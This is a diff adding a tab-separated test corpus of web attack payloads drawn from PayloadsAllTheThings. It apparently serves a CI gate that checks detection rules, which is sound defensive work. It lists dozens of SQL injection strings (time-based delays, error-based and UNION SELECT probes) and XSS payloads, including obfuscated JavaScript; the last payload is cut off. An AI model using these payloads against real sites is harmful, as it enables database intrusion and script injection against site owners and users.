@@ -1,0 +1,624 @@
+# Fresh-set sample for the CI quality gate: the STUDIED half only (compare_crs.fresh_half), up to 60 per list.
+# From PayloadsAllTheThings (https://github.com/swisskyrepo/PayloadsAllTheThings, MIT), commit 08ea40e.
+# class<TAB>list<TAB>payload
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	' waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	" waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	) waitfor delay '0:0:20' /*
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	) waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	)) waitfor delay '0:0:20' /*
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	)) waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	)))) waitfor delay '0:0:20' /*
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	)))) waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	))))) waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	') waitfor delay '0:0:20' /*
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	') waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	')) waitfor delay '0:0:20' /*
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	'))) waitfor delay '0:0:20' /*
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	'))) waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	"))) waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	')))) waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	")))) waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	"))))) waitfor delay '0:0:20' /*
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	"))))) waitfor delay '0:0:20' --
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	')))))) waitfor delay '0:0:20' /*
+sqli	FUZZDB_MSSQL-WHERE_Time.txt	")))))) waitfor delay '0:0:20' --
+sqli	FUZZDB_MySQL-WHERE_Time.txt	and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	' and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	" and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	" and 0=benchmark(3000000,MD5(1))%20--
+sqli	FUZZDB_MySQL-WHERE_Time.txt	" and 0=benchmark(3000000,MD5(1))%20%23
+sqli	FUZZDB_MySQL-WHERE_Time.txt	) and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	) and 0=benchmark(3000000,MD5(1))%20--
+sqli	FUZZDB_MySQL-WHERE_Time.txt	) and 0=benchmark(3000000,MD5(1))%20%23
+sqli	FUZZDB_MySQL-WHERE_Time.txt	)) and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	)) and 0=benchmark(3000000,MD5(1))%20%23
+sqli	FUZZDB_MySQL-WHERE_Time.txt	))) and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	)))) and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	)))) and 0=benchmark(3000000,MD5(1))%20--
+sqli	FUZZDB_MySQL-WHERE_Time.txt	)))) and 0=benchmark(3000000,MD5(1))%20%23
+sqli	FUZZDB_MySQL-WHERE_Time.txt	') and 0=benchmark(3000000,MD5(1))%20--
+sqli	FUZZDB_MySQL-WHERE_Time.txt	') and 0=benchmark(3000000,MD5(1))%20%23
+sqli	FUZZDB_MySQL-WHERE_Time.txt	')) and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	")) and 0=benchmark(3000000,MD5(1))%20--
+sqli	FUZZDB_MySQL-WHERE_Time.txt	")) and 0=benchmark(3000000,MD5(1))%20%23
+sqli	FUZZDB_MySQL-WHERE_Time.txt	'))) and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	'))) and 0=benchmark(3000000,MD5(1))%20--
+sqli	FUZZDB_MySQL-WHERE_Time.txt	'))) and 0=benchmark(3000000,MD5(1))%20%23
+sqli	FUZZDB_MySQL-WHERE_Time.txt	"))) and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	')))) and 0=benchmark(3000000,MD5(1))%20/*
+sqli	FUZZDB_MySQL-WHERE_Time.txt	')))) and 0=benchmark(3000000,MD5(1))%20--
+sqli	FUZZDB_MySQL-WHERE_Time.txt	")))) and 0=benchmark(3000000,MD5(1))%20--
+sqli	FUZZDB_MySQL-WHERE_Time.txt	")))) and 0=benchmark(3000000,MD5(1))%20%23
+sqli	Generic_ErrorBased.txt	ORDER BY 20#
+sqli	Generic_ErrorBased.txt	ORDER BY 15
+sqli	Generic_ErrorBased.txt	ORDER BY 16
+sqli	Generic_ErrorBased.txt	ORDER BY 31337--
+sqli	Generic_ErrorBased.txt	ORDER BY 8
+sqli	Generic_ErrorBased.txt	ORDER BY 11--
+sqli	Generic_ErrorBased.txt	ORDER BY 12
+sqli	Generic_ErrorBased.txt	OR x=y
+sqli	Generic_ErrorBased.txt	ORDER BY 4
+sqli	Generic_ErrorBased.txt	ORDER BY 21--
+sqli	Generic_ErrorBased.txt	ORDER BY 17--
+sqli	Generic_ErrorBased.txt	ORDER BY 10--
+sqli	Generic_ErrorBased.txt	ORDER BY 24
+sqli	Generic_ErrorBased.txt	AS INJECTX WHERE 1=1 AND 1=0
+sqli	Generic_ErrorBased.txt	AS INJECTX WHERE 1=1 AND 1=0#
+sqli	Generic_ErrorBased.txt	ORDER BY 22
+sqli	Generic_ErrorBased.txt	WHERE 1=1 AND 1=1#
+sqli	Generic_ErrorBased.txt	ORDER BY 11#
+sqli	Generic_ErrorBased.txt	HAVING 1=0#
+sqli	Generic_ErrorBased.txt	ORDER BY 22#
+sqli	Generic_ErrorBased.txt	ORDER BY 2#
+sqli	Generic_ErrorBased.txt	%' AND 8310=8311 AND '%'='
+sqli	Generic_ErrorBased.txt	OR 1=1#
+sqli	Generic_ErrorBased.txt	ORDER BY 31337#
+sqli	Generic_ErrorBased.txt	AND 7506=9091 AND ('5913=5913
+sqli	Generic_ErrorBased.txt	ORDER BY 9
+sqli	Generic_ErrorBased.txt	AND 7300=7300 AND 'pKlZ'='pKlY
+sqli	Generic_ErrorBased.txt	ORDER BY 14
+sqli	Generic_ErrorBased.txt	ORDER BY 11
+sqli	Generic_ErrorBased.txt	ORDER BY 26#
+sqli	Generic_ErrorBased.txt	ORDER BY 26
+sqli	Generic_ErrorBased.txt	ORDER BY 4#
+sqli	Generic_ErrorBased.txt	ORDER BY 10
+sqli	Generic_ErrorBased.txt	ORDER BY 27
+sqli	Generic_ErrorBased.txt	ORDER BY 6#
+sqli	Generic_ErrorBased.txt	ORDER BY 19#
+sqli	Generic_ErrorBased.txt	%' AND 8310=8310 AND '%'='
+sqli	Generic_ErrorBased.txt	ORDER BY 3
+sqli	Generic_ErrorBased.txt	ORDER BY 31337
+sqli	Generic_ErrorBased.txt	ORDER BY 1--
+sqli	Generic_ErrorBased.txt	ORDER BY 25#
+sqli	Generic_ErrorBased.txt	ORDER BY 6--
+sqli	Generic_ErrorBased.txt	OR 1=0--
+sqli	Generic_ErrorBased.txt	WHERE 1=1 AND 1=0--
+sqli	Generic_ErrorBased.txt	AND 7300=7300 AND 'pKlZ'='pKlZ
+sqli	Generic_ErrorBased.txt	AND 1083=1083 AND ('1427=1427
+sqli	Generic_ErrorBased.txt	ORDER BY 26--
+sqli	Generic_ErrorBased.txt	WHERE 1=1 AND 1=1
+sqli	Generic_ErrorBased.txt	ORDER BY 20--
+sqli	Generic_ErrorBased.txt	ORDER BY 3#
+sqli	Generic_ErrorBased.txt	and (select substring(@@version,3,1))='X'
+sqli	Generic_ErrorBased.txt	ORDER BY 4--
+sqli	Generic_ErrorBased.txt	ORDER BY 18#
+sqli	Generic_ErrorBased.txt	ORDER BY 2--
+sqli	Generic_ErrorBased.txt	OR 1=0#
+sqli	Generic_ErrorBased.txt	ORDER BY 17
+sqli	Generic_ErrorBased.txt	ORDER BY 18
+sqli	Generic_ErrorBased.txt	AND 1=1#
+sqli	Generic_ErrorBased.txt	HAVING 1=1
+sqli	Generic_ErrorBased.txt	ORDER BY 20
+sqli	Generic_TimeBased.txt	' or sleep(5)#
+sqli	Generic_TimeBased.txt	1) or sleep(5)#
+sqli	Generic_TimeBased.txt	")) or sleep(5)="
+sqli	Generic_TimeBased.txt	')) or sleep(5)='
+sqli	Generic_TimeBased.txt	;waitfor delay '0:0:5'--
+sqli	Generic_TimeBased.txt	);waitfor delay '0:0:5'--
+sqli	Generic_TimeBased.txt	");waitfor delay '0:0:5'--
+sqli	Generic_TimeBased.txt	pg_sleep(5)--
+sqli	Generic_TimeBased.txt	1 or pg_sleep(5)--
+sqli	Generic_TimeBased.txt	' or pg_sleep(5)--
+sqli	Generic_TimeBased.txt	1) or pg_sleep(5)--
+sqli	Generic_TimeBased.txt	') or pg_sleep(5)--
+sqli	Generic_TimeBased.txt	1)) or pg_sleep(5)--
+sqli	Generic_TimeBased.txt	")) or pg_sleep(5)--
+sqli	Generic_TimeBased.txt	"||pg_sleep(5)--
+sqli	Generic_TimeBased.txt	'||pg_sleep(5)--
+sqli	Generic_TimeBased.txt	1)||pg_sleep(5)--
+sqli	Generic_TimeBased.txt	")||pg_sleep(5)--
+sqli	Generic_TimeBased.txt	')||pg_sleep(5)--
+sqli	Generic_TimeBased.txt	"))||pg_sleep(5)--
+sqli	Generic_TimeBased.txt	'))||pg_sleep(5)--
+sqli	Generic_TimeBased.txt	AND (SELECT * FROM (SELECT(SLEEP(5)))bAKL) AND 'vRxe'='vRxe
+sqli	Generic_TimeBased.txt	AND (SELECT * FROM (SELECT(SLEEP(5)))YjoC) AND '%'='
+sqli	Generic_TimeBased.txt	SLEEP(5)#
+sqli	Generic_TimeBased.txt	SLEEP(5)="
+sqli	Generic_TimeBased.txt	SLEEP(5)='
+sqli	Generic_TimeBased.txt	or SLEEP(5)#
+sqli	Generic_TimeBased.txt	or SLEEP(5)--
+sqli	Generic_TimeBased.txt	or SLEEP(5)="
+sqli	Generic_TimeBased.txt	or SLEEP(5)='
+sqli	Generic_TimeBased.txt	waitfor delay '00:00:05'
+sqli	Generic_TimeBased.txt	waitfor delay '00:00:05'#
+sqli	Generic_TimeBased.txt	benchmark(50000000,MD5(1))--
+sqli	Generic_TimeBased.txt	or benchmark(50000000,MD5(1))#
+sqli	Generic_TimeBased.txt	or pg_SLEEP(5)
+sqli	Generic_TimeBased.txt	or pg_SLEEP(5)--
+sqli	Generic_TimeBased.txt	AnD SLEEP(5)
+sqli	Generic_TimeBased.txt	AnD SLEEP(5)--
+sqli	Generic_TimeBased.txt	AnD SLEEP(5)#
+sqli	Generic_TimeBased.txt	&&SLEEP(5)
+sqli	Generic_TimeBased.txt	&&SLEEP(5)--
+sqli	Generic_TimeBased.txt	' AnD SLEEP(5) ANd '1
+sqli	Generic_TimeBased.txt	'&&SLEEP(5)&&'1
+sqli	Generic_TimeBased.txt	ORDER BY SLEEP(5)
+sqli	Generic_TimeBased.txt	ORDER BY SLEEP(5)--
+sqli	Generic_TimeBased.txt	ORDER BY SLEEP(5)#
+sqli	Generic_TimeBased.txt	+benchmark(3200,SHA1(1))+'
+sqli	Generic_TimeBased.txt	+ SLEEP(10) + '
+sqli	Generic_TimeBased.txt	OR 2947=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2))))
+sqli	Generic_TimeBased.txt	AND 2947=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(1000000000/2))))
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT USER(),SLEEP(5)--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT SLEEP(5)--
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),3,4#
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28--
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6
+sqli	Generic_UnionSelect.txt	UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11--
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21#
+sqli	Generic_UnionSelect.txt	AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)))
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11#
+sqli	Generic_UnionSelect.txt	UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15#
+sqli	Generic_UnionSelect.txt	UNION SELECT @@VERSION,SLEEP(5),"'3
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16
+sqli	Generic_UnionSelect.txt	AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)+CHAR(65)+CHAR(113)+CHAR(112)))--
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12
+sqli	Generic_UnionSelect.txt	UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14#
+sqli	Generic_UnionSelect.txt	AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)))
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+sqli	Generic_UnionSelect.txt	AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)+CHAR(88)))--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23--
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25#
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7--
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15#
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5
+sqli	Generic_UnionSelect.txt	UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4--
+sqli	Generic_UnionSelect.txt	ORDER BY SLEEP(5)--
+sqli	Generic_UnionSelect.txt	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22
+sqli	Generic_UnionSelect.txt	AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)+CHAR(65)+CHAR(113)))
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13#
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11
+sqli	Generic_UnionSelect.txt	AND 5650=CONVERT(INT,(SELECT CHAR(113)+CHAR(106)+CHAR(122)+CHAR(106)+CHAR(113)+(SELECT (CASE WHEN (5650=5650) THEN CHAR(49) ELSE CHAR(48) END))+CHAR(113)+CHAR(112)+CHAR(106)+CHAR(107)+CHAR(113)))
+sqli	Generic_UnionSelect.txt	UNION ALL SELECT NULL
+xss	IntrudersXSS.txt	<scr<script>ipt>alert('XSS')</scr<script>ipt>
+xss	IntrudersXSS.txt	"><script>alert(String.fromCharCode(88,83,83))</script>
+xss	IntrudersXSS.txt	<img src=x onerror=alert('XSS');>
+xss	IntrudersXSS.txt	<img src=x:alert(alt) onerror=eval(src) alt=xss>
+xss	IntrudersXSS.txt	"><img src=x onerror=alert('XSS');>
+xss	IntrudersXSS.txt	"><img src=x onerror=alert(String.fromCharCode(88,83,83));>
+xss	IntrudersXSS.txt	<body onload=alert(/XSS/.source)>
+xss	IntrudersXSS.txt	<video/poster/onerror=alert(1)>
+xss	IntrudersXSS.txt	<video src=_ onloadstart="alert(1)">
+xss	IntrudersXSS.txt	<details/open/ontoggle="alert`1`">
+xss	IntrudersXSS.txt	data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMik+
+xss	IntrudersXSS.txt	" onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
+xss	IntrudersXSS.txt	';alert(String.fromCharCode(88,83,83))//';alert(String. fromCharCode(88,83,83))//";alert(String.fromCharCode (88,83,83))//";alert(String.fromCharCode(88,83,83))//-- ></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83)) </SCRIPT>
+xss	IntrudersXSS.txt	<object onbeforescriptexecute=confirm(0)>
+xss	IntrudersXSS.txt	<script>parent['alert'](1)</script>
+xss	IntrudersXSS.txt	<script>top['alert'](3)</script>
+xss	IntrudersXSS.txt	<iframe src="javascript:%61%6c%65%72%74%28%31%29"></iframe>
+xss	IntrudersXSS.txt	<script>$=~[];$={___:++$,$$$$:(![]+"")[$],__$:++$,$_$_:(![]+"")[$],_$_:++$,$_$$:({}+"")[$],$$_$:($[$]+"")[$],_$$:++$,$$$_:(!""+"")[$],$__:++$,$_$:++$,$$__:({}+"")[$],$$_:++$,$$$:++$,$___:++$,$__$:++$};$.$_=($.$_=$+"")[$.$_$]+($._$=$.$_[$.__$])+($.$$=($.$+"")[$.__$])+((!$)+"")[$._$$]+($.__=$.$_[$.$$_])+($.$=(!""+"")[$.__$])+($._=(!""+"")[$._$_])+$.$_[$.$_$]+$.__+$._$+$.$;$.$$=$.$+(!""+"")[$._$$]+$.__+$._+$.$+$.$$;$.$=($.___)[$.$_][$.$_];$.$($.$($.$$+"\""+$.$_$_+(![]+"")[$._$_]+$.$$$_+"\\"+$.__$+$.$$_+$._$_+$.__+"("+$.___+")"+"\"")())();</script>
+xss	IntrudersXSS.txt	<script>(+[])[([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!+[]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]])[+!+[]+[+[]]]+([][[]]+[])[+!+[]]+(![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[+!+[]]+([][[]]+[])[+[]]+([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!+[]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]])[+!+[]+[+[]]]+(!![]+[])[+!+[]]][([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!+[]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]])[+!+[]+[+[]]]+([][[]]+[])[+!+[]]+(![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[+!+[]]+([][[]]+[])[+[]]+([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!+[]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]])[+!+[]+[+[]]]+(!![]+[])[+!+[]]]((![]+[])[+!+[]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]+(!![]+[])[+[]]+([][([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!+[]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]])[+!+[]+[+[]]]+([][[]]+[])[+!+[]]+(![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[+!+[]]+([][[]]+[])[+[]]+([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!+[]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]])[+!+[]+[+[]]]+(!![]+[])[+!+[]]]+[])[[+!+[]]+[!+[]+!+[]+!+[]+!+[]]]+[+[]]+([][([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!+[]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]])[+!+[]+[+[]]]+([][[]]+[])[+!+[]]+(![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[+!+[]]+([][[]]+[])[+[]]+([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!+[]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!+[]+[])[+[]]+(!+[]+[])[!+[]+!+[]+!+[]]+(!+[]+[])[+!+[]]])[+!+[]+[+[]]]+(!![]+[])[+!+[]]]+[])[[+!+[]]